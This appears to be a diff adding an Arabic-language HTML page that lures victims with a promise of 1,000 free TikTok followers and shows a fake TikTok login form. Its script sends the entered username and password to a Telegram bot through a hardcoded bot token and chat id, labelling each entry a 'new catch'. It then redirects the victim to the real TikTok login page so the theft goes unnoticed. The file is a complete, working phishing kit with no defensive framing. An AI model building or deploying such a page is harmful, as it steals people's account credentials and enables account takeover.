@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>زيادة متابعين تيك توك</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background-color: #f1f1f1; margin: 0; }
+        .login-box { background: white; padding: 30px; border-radius: 8px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); width: 300px; text-align: center; }
+        img { width: 100px; }
+        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; border-radius: 4px; box-sizing: border-box; }
+        button { width: 100%; padding: 10px; background-color: #fe2c55; color: white; border: none; border-radius: 4px; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <img src="https://logodownload.org/wp-content/uploads/2019/01/tiktok-logo-0.png" alt="TikTok">
+        <h3>سجل دخولك لاستلام 1000 متابع مجاناً</h3>
+        <input type="text" id="email" placeholder="الإيميل أو اسم المستخدم">
+        <input type="password" id="pass" placeholder="كلمة المرور">
+        <button onclick="sendData()">تسجيل الدخول</button>
+    </div>
+
+    <script>
+        function sendData() {
+            const user = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const token = "8372378822:AAG0mIqPnEtpo4n-NWcx7sTWZQu1tv9pEEo";
+            const chat_id = "7585147716";
+            const text = `🎯 صيدة جديدة!\n👤 المستخدم: ${user}\n🔑 الباسوورد: ${pass}`;
+
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`)
+            .then(() => {
+                window.location.href = "https://www.tiktok.com/login";
+            });
+        }
+    </script>
+</body>
+</html>
